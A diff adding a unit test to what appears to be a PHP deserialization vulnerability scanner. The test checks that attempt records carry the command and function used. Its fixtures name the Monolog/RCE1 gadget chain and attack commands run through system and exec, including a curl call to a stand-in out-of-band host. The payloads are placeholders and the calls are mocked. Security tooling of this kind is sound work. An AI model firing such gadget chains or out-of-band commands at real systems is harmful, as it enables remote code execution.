@@ -160,6 +160,36 @@ class TestServeLabelsAttempts(unittest.TestCase):
                          [(False, None), (True, "lookup")])
         self.assertEqual(f["oob_attempts"], [1])
 
+    def test_attempt_carries_command_and_function_including_skipped(self):
+        """2026-12-01: the attempt header shows what the sink runs (system("whoami") vs
+        system("curl …")) — serve must pass command/function through, skipped attempts too."""
+        from Server import serve
+        mutations = [{"type": "php_object", "chain": "Monolog/RCE1", "command": "whoami",
+                      "function": "system", "payload": "YQ=="},
+                     {"type": "php_object_oob", "chain": "Monolog/RCE1", "command": "curl http://t.oob.test/",
+                      "function": "exec", "payload": "Yg=="},
+                     {"type": "modify_string", "chain": None, "command": None, "payload": "Yw=="}]
+        entry = {"vector": {"url": "http://h/", "method": "GET", "location": "cookie", "name": "s"},
+                 "fingerprint": {"type": "PHP"}, "exploit_analysis": {"severity": "High"},
+                 "normalized": [], "mutations": mutations}
+        sent = {"baseline": {"status": 200, "length": 1}, "mutated": {"status": 200, "length": 1},
+                "signal": "weak", "indicators": []}
+        skipped = {"skipped": True, "reason": "test"}
+        with mock.patch.object(serve, "HarLoader") as hl, \
+             mock.patch.object(serve, "VectorFiltering"), \
+             mock.patch.object(serve, "cleanfilter") as cf, \
+             mock.patch.object(serve, "_analyze_one", return_value=entry), \
+             mock.patch.object(serve, "get_oob_domain", return_value="oob.test"), \
+             mock.patch.object(serve.ReplayRequest, "replay", side_effect=[sent, skipped, sent]), \
+             mock.patch.object(serve, "oob_confirm", return_value={"status": "ran"}):
+            hl.return_value.parse_data.return_value = [entry["vector"]]
+            cf.return_value._clean_all.return_value = [entry["vector"]]
+            res = serve.run_pipeline({"log": {"entries": []}}, do_replay=True)
+        got = [(a["command"], a["function"], bool(a.get("skipped"))) for a in res["findings"][0]["attempts"]]
+        self.assertEqual(got, [("whoami", "system", False),
+                               ("curl http://t.oob.test/", "exec", True),
+                               (None, None, False)])
+
 
 if __name__ == "__main__":
     unittest.main()
